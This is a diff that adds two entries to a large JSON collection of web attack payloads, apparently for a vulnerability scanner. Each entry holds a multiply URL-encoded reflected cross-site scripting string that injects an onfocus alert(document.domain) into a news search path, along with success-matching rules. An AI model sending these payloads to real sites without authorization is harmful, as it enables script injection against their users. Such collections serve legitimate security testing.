@@ -30347,5 +30347,27 @@
       "expected_status_code": 200,
       "success_regex": "version|vulnerable"
     }
+  },
+  {
+    "payload_id": "OWP-475048",
+    "vulnerability_category": "Vulnerable & Outdated Components (CVE Paths)",
+    "target_technology": "Generic",
+    "injection_point": "path_parameter",
+    "payload_string": "/index.php?nv=news&op=search&q=%2525252522autofocus%252525252Fonfocus%252525253D%2525252522alert(document.domain)",
+    "validation": {
+      "expected_status_code": 200,
+      "success_regex": "version|vulnerable"
+    }
+  },
+  {
+    "payload_id": "OWP-475049",
+    "vulnerability_category": "Vulnerable & Outdated Components (CVE Paths)",
+    "target_technology": "Generic",
+    "injection_point": "path_parameter",
+    "payload_string": "/index.php?nv=news&op=search&q=%252522autofocus%25252Fonfocus%25253D%252522alert(document.domain)",
+    "validation": {
+      "expected_status_code": 200,
+      "success_regex": "version|vulnerable"
+    }
   }
 ]
